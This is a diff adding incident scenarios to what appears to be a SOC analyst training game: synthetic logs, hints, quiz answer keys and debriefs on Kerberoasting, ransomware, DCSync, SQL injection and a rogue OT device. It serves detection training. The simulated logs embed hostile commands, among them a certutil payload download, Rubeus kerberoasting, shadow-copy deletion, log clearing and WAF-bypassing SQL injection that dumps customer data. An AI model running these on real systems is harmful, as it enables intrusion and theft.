+// S7 Port scan from Nessus (BTP)
+SCENARIOS.push({
+  id: 'INC-26-1107', title: 'Internal Horizontal Port Scan Detected', rule: 'Network - Internal Host Scanning >100 Ports / >20 Hosts', severity: 'Low', difficulty: 'Beginner', time: T('2026-11-24 01:06:00'),
+  description: 'Internal host 10.10.5.50 connected to over 300 host:port combinations across 10.10.20.0/24 in under an hour. Identify the source and decide whether it is malicious.',
+  entities: { 'Source IP': '10.10.5.50', 'Target subnet': '10.10.20.0/24' },
+  events() {
+    const out = [], r = rng(77), ports = [21, 22, 23, 25, 53, 80, 110, 135, 139, 443, 445, 1433, 3306, 3389, 5985, 8080, 8443];
+    for (let i = 0; i < 320; i++) { const p = pick(r, ports); out.push({ _time: T('2026-11-24 01:00:00') + Math.floor(r() * 2700000), index: 'firewall', sourcetype: 'pan:traffic', host: 'NW-FW02', src_ip: '10.10.5.50', dest_ip: '10.10.20.' + (1 + Math.floor(r() * 60)), dest_port: p, protocol: 'tcp', action: r() < 0.7 ? 'allowed' : 'denied', rule: 'VulnScan-Allow-All', app: 'incomplete' }); }
+    for (let i = 0; i < 30; i++) out.push({ _time: T('2026-11-24 01:02:00') + i * 80000, index: 'wineventlog', sourcetype: 'WinEventLog:Security', host: 'NW-DC01', EventCode: 4624, signature: 'An account was successfully logged on', Account_Name: 'svc_nessus', Logon_Type: 3, Source_Network_Address: '10.10.5.50', Workstation_Name: 'NW-VULNSCAN01', Authentication_Package: 'NTLM' });
+    [17, 10, 3].forEach(d => out.push({ _time: T(`2026-11-${String(d).padStart(2,"0")} 01:00:00`), index: 'firewall', sourcetype: 'pan:traffic', host: 'NW-FW02', src_ip: '10.10.5.50', dest_ip: '10.10.20.1', dest_port: 22, protocol: 'tcp', action: 'allowed', rule: 'VulnScan-Allow-All', app: 'ssh' }));
+    return out.concat(noise(707, T('2026-11-24 00:30:00'), T('2026-11-24 02:00:00'), 40));
+  },
+  hints: ['Identify the source: index=assets ip=10.10.5.50', 'Is this recurring? index=firewall src_ip=10.10.5.50 | stats count earliest(_time) latest(_time) by rule', 'Look for an approved schedule: index=itsm scan'],
+  questions: [
+    { q: 'What is the hostname of 10.10.5.50?', type: 'text', answers: ['nw-vulnscan01'] },
+    { q: 'Which account authenticated from the scanner?', type: 'text', answers: ['svc_nessus'] },
+    { q: 'Which change record authorizes the activity?', type: 'text', answers: ['std-0007'] },
+    { q: 'Best follow-up?', type: 'mc', options: ['Isolate NW-VULNSCAN01 immediately', 'Close as Benign TP; suppress the rule for 10.10.5.50 during the STD-0007 window', 'Disable svc_nessus', 'Escalate to incident response'], answer: 1 },
+  ],
+  verdict: 'BTP',
+  debrief: 'The source is NW-VULNSCAN01, the Tenable Nessus scanner owned by Vulnerability Management. It authenticated as svc_nessus, matched firewall rule VulnScan-Allow-All, and recurs every Tuesday at 01:00 (Nov 3, 10, 17, 24), all covered by Standard Change STD-0007. The scanning is real and authorized, so this is a Benign True Positive. Tune with a time-bound suppression for 10.10.5.50 during the window rather than a blanket allowlist; you still want to know if the scanner scans at 2 PM on a Friday.',
+});
+
+// S8 Kerberoasting
+SCENARIOS.push({
+  id: 'INC-26-1108', title: 'Spike in RC4 Kerberos Service Ticket Requests', rule: 'AD - Possible Kerberoasting (Multiple RC4 TGS Requests)', severity: 'High', difficulty: 'Advanced', time: T('2026-11-24 11:43:00'),
+  description: 'One account requested many Kerberos service tickets with RC4-HMAC encryption in a short window. Confirm whether this is Kerberoasting and identify the source.',
+  entities: { 'Account': 'tnguyen', 'DC': 'NW-DC01', 'Event': '4769' },
+  events() {
+    const out = [], r = rng(88);
+    const spns = ['svc_sql', 'svc_backup', 'svc_sharepoint', 'svc_sccm', 'svc_exchange', 'svc_iis', 'svc_scada_hist', 'svc_reporting', 'svc_adfs', 'svc_veeam', 'svc_splunk', 'svc_jenkins', 'svc_mssql_dev', 'svc_crm'];
+    spns.forEach((s, i) => out.push({ _time: T('2026-11-24 11:42:10') + i * 1400, index: 'wineventlog', sourcetype: 'WinEventLog:Security', host: 'NW-DC01', EventCode: 4769, signature: 'A Kerberos service ticket was requested', Account_Name: 'tnguyen@NORTHWIND.LOCAL', Service_Name: s, Client_Address: '::ffff:10.10.14.114', Ticket_Encryption_Type: '0x17', Ticket_Options: '0x40810000', Failure_Code: '0x0' }));
+    for (let i = 0; i < 60; i++) { const id = pick(r, IDENTITY); out.push({ _time: T('2026-11-24 10:30:00') + Math.floor(r() * 7200000), index: 'wineventlog', sourcetype: 'WinEventLog:Security', host: 'NW-DC01', EventCode: 4769, signature: 'A Kerberos service ticket was requested', Account_Name: id.user + '@NORTHWIND.LOCAL', Service_Name: pick(r, ['NW-FS-HR02$', 'NW-FS-FIN01$', 'krbtgt', 'NW-SQL01$', 'svc_sharepoint']), Client_Address: '::ffff:' + id.ip, Ticket_Encryption_Type: '0x12', Ticket_Options: '0x40810000', Failure_Code: '0x0' }); }
+    out.push({ _time: T('2026-11-24 11:40:31'), index: 'edr', sourcetype: 'sysmon', host: 'WS-ENG-114', EventCode: 11, Image: 'C:\\Windows\\System32\\certutil.exe', TargetFilename: 'C:\\Users\\Public\\Music\\r.exe', User: 'NORTHWIND\\tnguyen' });
+    out.push({ _time: T('2026-11-24 11:40:29'), index: 'edr', sourcetype: 'sysmon', host: 'WS-ENG-114', EventCode: 1, Image: 'C:\\Windows\\System32\\certutil.exe', CommandLine: 'certutil.exe -urlcache -split -f http://203.0.113.200/r.exe C:\\Users\\Public\\Music\\r.exe', ParentImage: 'C:\\Windows\\System32\\cmd.exe', User: 'NORTHWIND\\tnguyen', Signed: 'true' });
+    out.push({ _time: T('2026-11-24 11:42:05'), index: 'edr', sourcetype: 'sysmon', host: 'WS-ENG-114', EventCode: 1, Image: 'C:\\Users\\Public\\Music\\r.exe', CommandLine: 'r.exe kerberoast /rc4opsec /outfile:C:\\Users\\Public\\Music\\h.txt /nowrap', ParentImage: 'C:\\Windows\\System32\\cmd.exe', User: 'NORTHWIND\\tnguyen', Signed: 'false', OriginalFileName: 'Rubeus.exe' });
+    out.push({ _time: T('2026-11-24 11:42:31'), index: 'edr', sourcetype: 'sysmon', host: 'WS-ENG-114', EventCode: 11, Image: 'C:\\Users\\Public\\Music\\r.exe', TargetFilename: 'C:\\Users\\Public\\Music\\h.txt', User: 'NORTHWIND\\tnguyen' });
+    return out.concat(noise(808, T('2026-11-24 11:00:00'), T('2026-11-24 12:30:00'), 50));
+  },
+  hints: ['Profile 4769s by encryption type: index=wineventlog EventCode=4769 | stats count dc(Service_Name) by Account_Name Ticket_Encryption_Type', 'Map Client_Address to a host: index=assets ip=10.10.14.114', 'Look at process activity on that host: index=edr host=WS-ENG-114 | table _time Image CommandLine OriginalFileName TargetFilename'],
+  questions: [
+    { q: 'What ticket encryption type indicates the attack (hex)?', type: 'text', answers: ['0x17', 'rc4', 'rc4-hmac'] },
+    { q: 'How many distinct service accounts were requested with that encryption type?', type: 'num', min: 14, max: 14 },
+    { q: 'What is the hostname of the source machine?', type: 'text', answers: ['ws-eng-114'] },
+    { q: 'What is the ORIGINAL file name of the tool used?', type: 'text', answers: ['rubeus.exe', 'rubeus'] },
+    { q: 'How was the tool downloaded to the host?', type: 'mc', options: ['PowerShell Invoke-WebRequest', 'certutil -urlcache', 'bitsadmin', 'Copied from USB'], answer: 1 },
+  ],
+  verdict: 'TP',
+  debrief: 'At 11:42, tnguyen\'s session on WS-ENG-114 requested 14 service tickets in 20 seconds, all RC4 (0x17). That stands out against a baseline of AES (0x12) requests. EDR shows certutil (a LOLBin) downloading r.exe from 203.0.113.200, which is Rubeus renamed (OriginalFileName) and run with "kerberoast /rc4opsec", writing hashes to h.txt. This is Kerberoasting (T1558.003). Offline cracking of any weak service account password will follow. Response: isolate WS-ENG-114, reset tnguyen, rotate all 14 service account passwords (25+ chars, or gMSA), prioritize svc_scada_hist and svc_backup, enforce AES-only, and block 203.0.113.200. Compare with INC-26-1110.',
+});
+
+// S9 Ransomware precursor
+SCENARIOS.push({
+  id: 'INC-26-1109', title: 'Shadow Copy Deletion on HR File Server', rule: 'Endpoint - Inhibit System Recovery (vssadmin/wbadmin/bcdedit)', severity: 'Critical', difficulty: 'Intermediate', time: T('2026-11-24 04:16:00'),
+  description: 'Commands deleting Volume Shadow Copies and backup catalogs ran on NW-FS-HR02. This often comes just before ransomware encryption. Act fast: identify the binary, the account, the entry point, and the impact.',
+  entities: { 'Host': 'NW-FS-HR02 (10.10.30.12)', 'Commands': 'vssadmin, wbadmin, bcdedit' },
+  events() {
+    const out = [], h = 'NW-FS-HR02', bad = 'C:\\ProgramData\\svchost.exe', r = rng(99), user = 'NORTHWIND\\bwhite_adm';
+    out.push({ _time: T('2026-11-24 04:12:08'), index: 'wineventlog', sourcetype: 'WinEventLog:Security', host: h, EventCode: 4624, signature: 'An account was successfully logged on', Account_Name: 'bwhite_adm', Logon_Type: 10, Source_Network_Address: '10.10.14.201', Workstation_Name: 'WS-IT-201', Authentication_Package: 'Negotiate' });
+    out.push({ _time: T('2026-11-24 04:13:40'), index: 'edr', sourcetype: 'sysmon', host: h, EventCode: 11, Image: 'C:\\Windows\\System32\\rdpclip.exe', TargetFilename: bad, User: user });
+    out.push({ _time: T('2026-11-24 04:15:02'), index: 'edr', sourcetype: 'sysmon', host: h, EventCode: 1, Image: bad, CommandLine: bad + ' -enc-all -note README_RESTORE.txt', ParentImage: 'C:\\Windows\\explorer.exe', User: user, Signed: 'false', Hashes: 'SHA256=4B1D0C9E7A2F3E6D5C8B1A0F9E7D6C5B4A3F2E1D0C9B8A7F6E5D4C3B2A1F0E9D' });
+    [['C:\\Windows\\System32\\vssadmin.exe', 'vssadmin.exe delete shadows /all /quiet'], ['C:\\Windows\\System32\\wbadmin.exe', 'wbadmin delete catalog -quiet'], ['C:\\Windows\\System32\\bcdedit.exe', 'bcdedit /set {default} recoveryenabled No'], ['C:\\Windows\\System32\\bcdedit.exe', 'bcdedit /set {default} bootstatuspolicy ignoreallfailures'], ['C:\\Windows\\System32\\wevtutil.exe', 'wevtutil cl System']].forEach((c, i) =>
+      out.push({ _time: T('2026-11-24 04:15:20') + i * 9000, index: 'edr', sourcetype: 'sysmon', host: h, EventCode: 1, Image: c[0], CommandLine: c[1], ParentImage: bad, User: user, Signed: 'true' }));
+    const dirs = ['Benefits', 'Payroll', 'Recruiting', 'Employee_Relations', 'Policies'], ext = ['docx', 'xlsx', 'pdf'];
+    for (let i = 0; i < 220; i++) out.push({ _time: T('2026-11-24 04:21:00') + i * 700, index: 'edr', sourcetype: 'sysmon', host: h, EventCode: 11, Image: bad, TargetFilename: `D:\\Shares\\HR\\${pick(r, dirs)}\\file_${1000 + i}.${pick(r, ext)}.lockd`, User: user });
+    dirs.forEach((d, i) => out.push({ _time: T('2026-11-24 04:21:30') + i * 5000, index: 'edr', sourcetype: 'sysmon', host: h, EventCode: 11, Image: bad, TargetFilename: `D:\\Shares\\HR\\${d}\\README_RESTORE.txt`, User: user }));
+    out.push({ _time: T('2026-11-24 04:10:51'), index: 'wineventlog', sourcetype: 'WinEventLog:Security', host: 'NW-DC01', EventCode: 4624, signature: 'An account was successfully logged on', Account_Name: 'bwhite_adm', Logon_Type: 3, Source_Network_Address: '10.10.14.201', Workstation_Name: 'WS-IT-201', Authentication_Package: 'Kerberos' });
+    return out.concat(noise(909, T('2026-11-24 03:45:00'), T('2026-11-24 04:45:00'), 50, ['auth', 'fw', 'svchost', 'svchost']));
+  },
+  hints: ['What launched vssadmin? index=edr host=NW-FS-HR02 EventCode=1 | table _time Image CommandLine ParentImage User Signed', 'Compare the svchost.exe paths: index=edr Image=*svchost.exe | stats count by Image ParentImage Signed', 'How did the account get there? index=wineventlog host=NW-FS-HR02 EventCode=4624 | table _time Account_Name Logon_Type Source_Network_Address ... then check index=hr for that person'],
+  questions: [
+    { q: 'Full path of the malicious binary?', type: 'text', answers: ['c:\\programdata\\svchost.exe'] },
+    { q: 'Which account was used?', type: 'text', answers: ['bwhite_adm', 'northwind\\bwhite_adm'] },
+    { q: 'What logon type / method was used to access the server?', type: 'mc', options: ['Type 3 - Network (SMB)', 'Type 10 - RemoteInteractive (RDP)', 'Type 2 - Interactive (console)', 'Type 5 - Service'], answer: 1 },
+    { q: 'What file extension is appended to encrypted files?', type: 'text', answers: ['.lockd', 'lockd'] },
+    { q: 'Why is this account usage especially suspicious?', type: 'mc', options: ['bwhite is a new hire', 'bwhite is on PTO through 2026-11-30 with no laptop', 'bwhite_adm is a service account', 'bwhite resigned'], answer: 1 },
+    { q: 'Immediate first response action?', type: 'mc', options: ['Email the user to ask about it', 'Isolate NW-FS-HR02 and WS-IT-201, disable bwhite_adm, and engage incident response', 'Restore files from shadow copies', 'Reboot the file server'], answer: 1 },
+  ],
+  verdict: 'TP',
+  debrief: 'This is active ransomware. bwhite_adm RDPed (Logon Type 10) into NW-FS-HR02 from WS-IT-201 at 04:12, even though Brian White is on PTO with no laptop, so the credentials and/or his workstation are compromised. A file arrived via the RDP clipboard (rdpclip.exe) as C:\\ProgramData\\svchost.exe, an unsigned binary masquerading as a system process (T1036.005); the real one lives in System32 with parent services.exe. It ran vssadmin, wbadmin, and bcdedit (T1490), cleared logs (T1070.001), and from 04:21 began encrypting HR shares with the .lockd extension and dropping README_RESTORE.txt (T1486). Response: isolate both hosts, disable bwhite_adm and reset Tier-0 credentials, invoke the IR plan, preserve memory, check backup integrity, and hunt the hash on all servers.',
+});
+
+// S10 Unauthorized Domain Admin
+SCENARIOS.push({
+  id: 'INC-26-1110', title: 'New Account Added to Domain Admins', rule: 'AD - Member Added to Privileged Group', severity: 'Critical', difficulty: 'Advanced', time: T('2026-11-24 13:07:00'),
+  description: "A newly created account, svc_sqlreport, was added to Domain Admins by jdoe_adm. An analyst on shift says there is a change ticket for svc_sqlreport. Verify whether the ticket really authorizes this.",
+  entities: { 'New account': 'svc_sqlreport', 'Actor': 'jdoe_adm', 'Group': 'Domain Admins' },
+  events() {
+    const out = [], dc = 'NW-DC01';
+    for (let d = 17; d <= 23; d++) if (d !== 22 && d !== 23) out.push({ _time: T(`2026-11-${d} 09:1${d % 10}:00`), index: 'wineventlog', sourcetype: 'WinEventLog:Security', host: dc, EventCode: 4624, signature: 'An account was successfully logged on', Account_Name: 'jdoe_adm', Logon_Type: 3, Source_Network_Address: '10.10.2.21', Workstation_Name: 'PAW-JDOE01', Authentication_Package: 'Kerberos' });
+    out.push({ _time: T('2026-11-24 13:03:12'), index: 'wineventlog', sourcetype: 'WinEventLog:Security', host: dc, EventCode: 4624, signature: 'An account was successfully logged on', Account_Name: 'jdoe_adm', Logon_Type: 3, Source_Network_Address: '10.10.14.114', Workstation_Name: 'WS-ENG-114', Authentication_Package: 'NTLM' });
+    out.push({ _time: T('2026-11-24 13:05:01'), index: 'wineventlog', sourcetype: 'WinEventLog:Security', host: dc, EventCode: 4720, signature: 'A user account was created', Subject_Account_Name: 'jdoe_adm', Target_Account_Name: 'svc_sqlreport', Source_Network_Address: '10.10.14.114' });
+    out.push({ _time: T('2026-11-24 13:05:02'), index: 'wineventlog', sourcetype: 'WinEventLog:Security', host: dc, EventCode: 4722, signature: 'A user account was enabled', Subject_Account_Name: 'jdoe_adm', Target_Account_Name: 'svc_sqlreport' });
+    out.push({ _time: T('2026-11-24 13:06:15'), index: 'wineventlog', sourcetype: 'WinEventLog:Security', host: dc, EventCode: 4728, signature: 'A member was added to a security-enabled global group', Subject_Account_Name: 'jdoe_adm', Member_Name: 'CN=svc_sqlreport,OU=Service Accounts,DC=northwind,DC=local', Group_Name: 'Domain Admins' });
+    out.push({ _time: T('2026-11-24 13:09:44'), index: 'wineventlog', sourcetype: 'WinEventLog:Security', host: dc, EventCode: 4624, signature: 'An account was successfully logged on', Account_Name: 'svc_sqlreport', Logon_Type: 3, Source_Network_Address: '10.10.14.114', Workstation_Name: 'WS-ENG-114', Authentication_Package: 'NTLM' });
+    out.push({ _time: T('2026-11-24 13:11:02'), index: 'wineventlog', sourcetype: 'WinEventLog:Security', host: 'NW-DC02', EventCode: 4624, signature: 'An account was successfully logged on', Account_Name: 'svc_sqlreport', Logon_Type: 3, Source_Network_Address: '10.10.14.114', Workstation_Name: 'WS-ENG-114', Authentication_Package: 'NTLM' });
+    out.push({ _time: T('2026-11-24 13:12:30'), index: 'wineventlog', sourcetype: 'WinEventLog:Security', host: dc, EventCode: 4662, signature: 'An operation was performed on an object', Subject_Account_Name: 'svc_sqlreport', Object_Name: 'DC=northwind,DC=local', Properties: 'DS-Replication-Get-Changes-All {1131f6ad-9c07-11d1-f79f-00c04fc2dcd2}', Source_Network_Address: '10.10.14.114' });
+    out.push({ _time: T('2026-11-18 14:02:00'), index: 'wineventlog', sourcetype: 'WinEventLog:Security', host: dc, EventCode: 4728, signature: 'A member was added to a security-enabled global group', Subject_Account_Name: 'jdoe_adm', Member_Name: 'CN=Ana Garcia,OU=Users,DC=northwind,DC=local', Group_Name: 'AP-Approvers' });
+    return out.concat(noise(1010, T('2026-11-24 12:30:00'), T('2026-11-24 13:30:00'), 50));
+  },
+  hints: ['Read the ticket carefully: index=itsm svc_sqlreport | table number short_description state start end notes', 'Where does jdoe_adm normally log in from? index=wineventlog Account_Name=jdoe_adm EventCode=4624 | stats count by Source_Network_Address Workstation_Name', 'What did svc_sqlreport do after being added? index=wineventlog svc_sqlreport | table _time host EventCode signature Properties'],
+  questions: [
+    { q: 'Does CHG0046102 authorize this activity?', type: 'mc', options: ['Yes - the account name matches', 'No - it only authorizes SQL-Report-Readers membership and is scheduled for 2026-11-26', 'Yes - jdoe_adm is the implementer', 'There is no ticket'], answer: 1 },
+    { q: 'From which workstation did jdoe_adm perform the change?', type: 'text', answers: ['ws-eng-114'] },
+    { q: 'What is jdoe_adm\'s normal source workstation?', type: 'text', answers: ['paw-jdoe01'] },
+    { q: 'What dangerous AD operation did svc_sqlreport perform at 13:12?', type: 'mc', options: ['Password change', 'DCSync (DS-Replication-Get-Changes-All)', 'GPO modification', 'Account lockout'], answer: 1 },
+    { q: 'This host was also involved in which other incident in the queue?', type: 'text', answers: ['inc-26-1108', '1108', 'kerberoasting'] },
+  ],
+  verdict: 'TP',
+  debrief: 'CHG0046102 only covers creating svc_sqlreport in SQL-Report-Readers on 2026-11-26. It does not cover Domain Admins membership today. jdoe_adm normally works from PAW-JDOE01 (Kerberos) but this time authenticated from WS-ENG-114 via NTLM. That is the same host that Kerberoasted in INC-26-1108, suggesting stolen credentials or pass-the-hash. The attacker created a look-alike account matching a pending ticket to blend in (T1136.002, T1098), added it to Domain Admins, and within 6 minutes ran DCSync (T1003.006) and could have every domain hash, including krbtgt. Response: declare a major incident, remove and disable svc_sqlreport, disable jdoe_adm, isolate WS-ENG-114, plan a double krbtgt reset, and start Tier-0 compromise recovery.',
+});
+
+// S11 SQL Injection
+SCENARIOS.push({
+  id: 'INC-26-1111', title: 'SQL Injection Attempts Against Customer Billing Portal', rule: 'Web - SQL Injection Patterns Detected (WAF + Access Logs)', severity: 'High', difficulty: 'Intermediate', time: T('2026-11-23 14:21:00'),
+  description: 'The WAF blocked many SQL injection attempts against the customer billing portal API. Find out whether any attempts got past the WAF and whether data was returned.',
+  entities: { 'Target': 'NW-WEB-PORTAL01', 'URI': '/api/billing', 'Source IP': '198.51.100.88' },
+  events() {
+    const out = [], r = rng(111), h = 'NW-WEB-PORTAL01', ua = 'sqlmap/1.8.2#stable (https://sqlmap.org)', ip = '198.51.100.88';
+    const web = (t, cip, m, uri, st, b, u) => { const e = { _time: t, index: 'web', sourcetype: 'access_combined', host: h, clientip: cip, method: m, uri: uri, status: st, bytes: b, useragent: u }; e._raw = `${cip} - - [${fmtTime(t)}] "${m} ${uri} HTTP/1.1" ${st} ${b} "-" "${u}"`; return e; };
+    ['/', '/login', '/api/billing?account_id=10023', '/robots.txt', '/api/health'].forEach((u, i) => out.push(web(T('2026-11-23 13:58:00') + i * 3000, ip, 'GET', u, 200, 2400 + i * 113, 'Mozilla/5.0 (X11; Linux x86_64) Firefox/120.0')));
+    const pl = ["'", "' OR '1'='1", "1 AND 1=1", "1' AND SLEEP(5)-- -", "1 UNION SELECT NULL--", "1 UNION SELECT NULL,NULL--", "1' ORDER BY 5-- -", "1 AND extractvalue(1,concat(0x7e,version()))", "1;WAITFOR DELAY '0:0:5'--"];
+    let t = T('2026-11-23 14:00:00');
+    for (let i = 0; i < 140; i++) { const p = encodeURIComponent('10023' + pick(r, pl)); out.push(web(t, ip, 'GET', '/api/billing?account_id=' + p, 403, 312, ua)); out.push({ _time: t + 20, index: 'waf', sourcetype: 'waf:alert', host: 'NW-WAF01', src_ip: ip, uri: '/api/billing', action: 'blocked', rule_id: pick(r, ['942100', '942190', '942260']), rule_name: 'SQL Injection Attack Detected', severity: 'critical' }); t += 7000 + Math.floor(r() * 2000); }
+    const ok = ['10023/**/%2F*!50000UNION*%2F/**/SELECT/**/NULL,NULL,NULL--', '10023/**/%2F*!50000UNION*%2F/**/SELECT/**/version(),NULL,NULL--', '10023/**/%2F*!50000UNION*%2F/**/SELECT/**/table_name,NULL,NULL/**/FROM/**/information_schema.tables--', '10023/**/%2F*!50000UNION*%2F/**/SELECT/**/column_name,NULL,NULL/**/FROM/**/information_schema.columns/**/WHERE/**/table_name=%27customers%27--', '10023/**/%2F*!50000UNION*%2F/**/SELECT/**/account_no,email,payment_last4/**/FROM/**/customers--'];
+    const sz = [2650, 2711, 18440, 6120, 248331];
+    ok.forEach((p, i) => out.push(web(T('2026-11-23 14:18:10') + i * 21000, ip, 'GET', '/api/billing?account_id=' + p, 200, sz[i], ua)));
+    for (let i = 0; i < 90; i++) out.push(web(T('2026-11-23 13:40:00') + Math.floor(r() * 3600000), '203.0.113.' + (10 + Math.floor(r() * 80)), pick(r, ['GET', 'GET', 'POST']), pick(r, ['/', '/login', '/api/billing?account_id=' + (10000 + Math.floor(r() * 900)), '/static/app.js', '/api/payments']), 200, 1500 + Math.floor(r() * 9000), 'Mozilla/5.0 (iPhone; CPU iPhone OS 18_1) Safari/604.1'));
+    return out;
+  },
+  hints: ['Profile the attacker: index=web clientip=198.51.100.88 | stats count by status useragent', 'Which injection requests were NOT blocked? index=web clientip=198.51.100.88 status=200 UNION | table _time uri bytes', 'Compare response sizes: index=web clientip=198.51.100.88 | stats max(bytes) avg(bytes) by status'],
+  questions: [
+    { q: 'What tool did the attacker use?', type: 'text', answers: ['sqlmap'] },
+    { q: 'How many requests containing UNION returned HTTP 200?', type: 'num', min: 5, max: 5 },
+    { q: 'What WAF evasion technique allowed the bypass?', type: 'mc', options: ['Case variation (UnIoN)', 'MySQL versioned inline comments /*!50000UNION*/ with comment spacing', 'Double URL encoding', 'HTTP parameter pollution'], answer: 1 },
+    { q: 'Size in bytes of the largest response (likely data exfiltration)?', type: 'num', min: 248331, max: 248331 },
+    { q: 'Which database table was dumped?', type: 'text', answers: ['customers'] },
+  ],
+  verdict: 'TP',
+  debrief: 'After a short manual recon, sqlmap from 198.51.100.88 sent about 140 classic payloads, all blocked by the WAF with 403s. It then switched to MySQL versioned comments (/*!50000UNION*/) plus /**/ spacing, which bypassed the WAF. Five UNION queries returned 200: version, schema enumeration, column enumeration of "customers", and finally a 248 KB dump of account_no, email, and payment_last4 (T1190 with data exfiltration). This is a confirmed breach of customer data and may trigger notification obligations. Response: block the IP, take the endpoint offline or hotfix with parameterized queries, update WAF rules, preserve logs, scope affected records, and engage Legal/Privacy.',
+});
+
+// S12 OT Modbus
+SCENARIOS.push({
+  id: 'INC-26-1112', title: 'Unauthorized Modbus Write to Plant RTU', rule: 'OT - Modbus Write from Unauthorized Source (OT NDR)', severity: 'Critical', difficulty: 'Advanced', time: T('2026-11-24 15:23:00'),
+  description: 'The OT network sensor saw Modbus write function codes sent to RTU-PLT14 from an IP not on the authorized engineering list. Identify the source device, what was written, and how it got onto the network. Keep in mind that OT response priorities differ from IT.',
+  entities: { 'Target': 'RTU-PLT14 (10.50.2.10)', 'Source IP': '10.50.1.77', 'Protocol': 'Modbus/TCP 502' },
+  events() {
+    const out = [], rtu = '10.50.2.10';
+    for (let t = T('2026-11-24 15:00:00'); t < T('2026-11-24 15:40:00'); t += 10000) out.push({ _time: t, index: 'ot', sourcetype: 'zeek:modbus', host: 'ot-sensor-sub14', src_ip: '10.50.1.20', dest_ip: rtu, dest_port: 502, unit_id: 1, func_code: 3, func_name: 'READ_HOLDING_REGISTERS', register: '40001-40020', value: 'n/a', exception: 'none' });
+    out.push({ _time: T('2026-11-24 14:57:12'), index: 'network', sourcetype: 'cisco:ios', host: 'OT-SW-PLT14', interface: 'Gi1/0/22', event: '%LINK-3-UPDOWN', message: 'Interface GigabitEthernet1/0/22, changed state to up', port_description: 'SPARE - control room rack 2' });
+    out.push({ _time: T('2026-11-24 14:57:15'), index: 'network', sourcetype: 'cisco:ios', host: 'OT-SW-PLT14', interface: 'Gi1/0/22', event: '%PM-4-ERR_DISABLE_WARN', message: 'port-security not configured on Gi1/0/22 (spare)', port_description: 'SPARE - control room rack 2' });
+    out.push({ _time: T('2026-11-24 14:58:03'), index: 'dhcp', sourcetype: 'dhcp:lease', host: 'OT-SW-PLT14', ip: '10.50.1.77', mac: 'b8:27:eb:4c:11:9a', hostname: 'kali', vendor: 'Raspberry Pi Foundation', action: 'DHCPACK', interface: 'Gi1/0/22' });
+    for (let i = 0; i < 25; i++) out.push({ _time: T('2026-11-24 15:05:00') + i * 2500, index: 'ot', sourcetype: 'zeek:conn', host: 'ot-sensor-sub14', src_ip: '10.50.1.77', dest_ip: '10.50.' + (i < 12 ? '1.' : '2.') + (i % 12 + 1), dest_port: pick(rng(i + 5), [502, 20000, 102, 44818]), proto: 'tcp', conn_state: i % 4 ? 'REJ' : 'SF' });
+    out.push({ _time: T('2026-11-24 15:20:40'), index: 'ot', sourcetype: 'zeek:modbus', host: 'ot-sensor-sub14', src_ip: '10.50.1.77', dest_ip: rtu, dest_port: 502, unit_id: 1, func_code: 3, func_name: 'READ_HOLDING_REGISTERS', register: '40001-40100', value: 'n/a', exception: 'none' });
+    out.push({ _time: T('2026-11-24 15:22:04'), index: 'ot', sourcetype: 'zeek:modbus', host: 'ot-sensor-sub14', src_ip: '10.50.1.77', dest_ip: rtu, dest_port: 502, unit_id: 1, func_code: 6, func_name: 'WRITE_SINGLE_REGISTER', register: '40011', value: '0', exception: 'none' });
+    out.push({ _time: T('2026-11-24 15:22:31'), index: 'ot', sourcetype: 'zeek:modbus', host: 'ot-sensor-sub14', src_ip: '10.50.1.77', dest_ip: rtu, dest_port: 502, unit_id: 1, func_code: 6, func_name: 'WRITE_SINGLE_REGISTER', register: '40012', value: '0', exception: 'none' });
+    out.push({ _time: T('2026-11-24 15:22:55'), index: 'ot', sourcetype: 'zeek:modbus', host: 'ot-sensor-sub14', src_ip: '10.50.1.77', dest_ip: rtu, dest_port: 502, unit_id: 1, func_code: 16, func_name: 'WRITE_MULTIPLE_REGISTERS', register: '40050-40053', value: '0,0,0,0', exception: 'ILLEGAL_DATA_ADDRESS' });
+    out.push({ _time: T('2026-11-24 15:22:05'), index: 'ot', sourcetype: 'nozomi:alert', host: 'ot-sensor-sub14', src_ip: '10.50.1.77', dest_ip: rtu, alert: 'SIGN:MODBUS-WRITE-UNAUTH', description: 'Modbus write from source not in authorized engineering list (allowed: 10.50.1.10)', risk: 9 });
+    out.push({ _time: T('2026-11-24 15:05:02'), index: 'ot', sourcetype: 'nozomi:alert', host: 'ot-sensor-sub14', src_ip: '10.50.1.77', dest_ip: '10.50.0.0/16', alert: 'SIGN:NEW-NODE / NETWORK-SCAN', description: 'New node observed performing TCP scan of OT subnets', risk: 7 });
+    return out;
+  },
+  hints: ['Identify the source device: index=dhcp ip=10.50.1.77 and index=assets ip=10.50.1.77', 'What was written? index=ot src_ip=10.50.1.77 sourcetype=zeek:modbus | table _time func_code func_name register value exception', 'How did it connect? index=network host=OT-SW-PLT14 | table _time interface message port_description ... and check index=itsm for RTU maintenance'],
+  questions: [
+    { q: 'What hostname did the rogue device report via DHCP?', type: 'text', answers: ['kali'] },
+    { q: 'Which Modbus function code was used for the single-register writes?', type: 'num', min: 6, max: 6 },
+    { q: 'Which switch port was the device plugged into?', type: 'text', answers: ['gi1/0/22', 'gigabitethernet1/0/22'] },
+    { q: 'Is there approved maintenance for RTU-PLT14 today?', type: 'mc', options: ['Yes - CHG0046230 covers it', 'No - CHG0046230 is scheduled for 2026-12-02 and only from EWS-SCADA01', 'Yes - STD-0007 covers it', 'No ticket is required for OT'], answer: 1 },
+    { q: 'Most appropriate response?', type: 'mc', options: ['Immediately power-cycle RTU-PLT14', 'Ignore - writes of 0 are harmless', 'Engage OT/ICS IR and the control room; verify RTU state/setpoints; disable Gi1/0/22 per OT procedure; dispatch field personnel', 'Run an aggressive Nmap scan of the OT network to find other devices'], answer: 2 },
+  ],
+  verdict: 'TP',
+  debrief: 'A Raspberry Pi with hostname "kali" was plugged into a spare, unsecured port (Gi1/0/22, no port-security) in the Plant 14 control room at 14:57. It got DHCP 10.50.1.77, scanned OT subnets on Modbus/DNP3/S7/EtherNet-IP ports, read the RTU register map, then wrote 0 to holding registers 40011/40012 (FC 6) and tried a multi-register write (FC 16). That last write failed with ILLEGAL_DATA_ADDRESS. This maps to ATT&CK for ICS T0855 (Unauthorized Command Message) and T0836 (Modify Parameter). The only approved RTU work is CHG0046230 on 12/02 from EWS-SCADA01. This is also a physical security breach. Response: engage OT IR and the control room immediately, verify process state and setpoints, contain per OT safety procedures (disable the port, dispatch field staff and security, don\'t power-cycle the RTU), preserve PCAP, and assess regulatory reporting obligations.',
+});
+
+// S13 DGA FP
+SCENARIOS.push({
